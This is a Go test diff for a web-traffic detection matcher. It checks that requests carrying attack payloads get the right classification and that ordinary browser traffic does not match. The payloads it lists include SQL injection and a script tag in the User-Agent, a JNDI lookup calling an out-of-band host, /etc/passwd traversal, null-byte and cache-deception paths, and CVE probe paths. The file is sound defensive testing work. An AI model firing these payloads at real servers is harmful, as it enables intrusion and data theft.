@@ -128,3 +128,48 @@ func BenchmarkMatch(b *testing.B) {
 		Match(reqs[i%len(reqs)], "")
 	}
 }
+
+// The elite-tier gaps found by an external red-team run: verbs, cache deception, null bytes,
+// header-borne payloads that drains do carry (user agent, referer) and 200-answered CVE markers.
+func TestEliteTier(t *testing.T) {
+	for _, c := range []struct {
+		r      sensor.Request
+		family string
+	}{
+		{sensor.Request{RawPath: "/", Method: "PROPFIND", UserAgent: chrome, Status: 405}, "protocol_abuse"},
+		{sensor.Request{RawPath: "/", Method: "TRACE", UserAgent: chrome, Status: 405}, "protocol_abuse"},
+		{sensor.Request{RawPath: "/api/settings/profile.css", Method: "GET", UserAgent: chrome, Status: 200}, "protocol_abuse"},
+		{sensor.Request{RawPath: "/account;x.css", UserAgent: chrome, Status: 200}, "protocol_abuse"},
+		{sensor.Request{RawPath: "/account%23.js", UserAgent: chrome, Status: 200}, "protocol_abuse"},
+		{sensor.Request{RawPath: "/admin%00.css", UserAgent: chrome, Status: 200}, "protocol_abuse"},
+		{sensor.Request{RawPath: "/download?f=report.pdf%00.txt", UserAgent: chrome, Status: 200}, "protocol_abuse"},
+		{sensor.Request{RawPath: "/api/users?$where=sleep(1000)", UserAgent: chrome, Status: 200}, "traversal_injection"},
+		{sensor.Request{RawPath: "/", UserAgent: "Mozilla/5.0' OR 1=1-- ", Status: 200}, "traversal_injection"},
+		{sensor.Request{RawPath: "/", UserAgent: "<script>alert(1)</script>", Status: 200}, "traversal_injection"},
+		{sensor.Request{RawPath: "/", UserAgent: chrome, Referer: "https://x.com/?a=${jndi:ldap://e.oast.fun/a}", Status: 200}, "oob_callback"},
+		{sensor.Request{RawPath: "/", UserAgent: chrome, Referer: "https://x.com/../../etc/passwd", Status: 200}, "traversal_injection"},
+		{sensor.Request{RawPath: "/blog?__nextDataReq=1", UserAgent: chrome, Status: 200}, "cve_exploit"},
+		{sensor.Request{RawPath: "/@fs/etc/passwd?import&raw??", UserAgent: chrome, Status: 200}, "cve_exploit"},
+		{sensor.Request{RawPath: "/p/u/doAuthentication.do", UserAgent: chrome, Status: 404}, "cve_exploit"},
+		{sensor.Request{RawPath: "/hax?jsp=/app/rest/users;.jsp", UserAgent: chrome, Status: 404}, "cve_exploit"},
+	} {
+		if h := Match(c.r, ""); h.Family != c.family {
+			t.Errorf("%+v = %q %q, want %q", c.r, h.Family, h.Name, c.family)
+		}
+	}
+	for _, r := range []sensor.Request{ // ordinary traffic the new checks must leave alone
+		{RawPath: "/", Method: "GET", UserAgent: chrome, Status: 200},
+		{RawPath: "/api/data", Method: "OPTIONS", UserAgent: chrome, Status: 204},
+		{RawPath: "/api/og.png", UserAgent: chrome, Status: 200},
+		{RawPath: "/api/script.js", UserAgent: chrome, Status: 200},
+		{RawPath: "/styles/site.css", UserAgent: chrome, Status: 200},
+		{RawPath: "/_next/static/css/app.css", UserAgent: chrome, Status: 200},
+		{RawPath: "/", UserAgent: chrome, Referer: "https://www.google.com/search?q=union+select+%3Cscript%3E", Status: 200},
+		{RawPath: "/", UserAgent: "Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.1 Mobile/15E148 Safari/604.1", Status: 200},
+		{RawPath: "/pricing?price=$10", UserAgent: chrome, Status: 200},
+	} {
+		if h := Match(r, ""); h.Family != "" {
+			t.Errorf("normal %+v matched %q %q", r, h.Family, h.Name)
+		}
+	}
+}
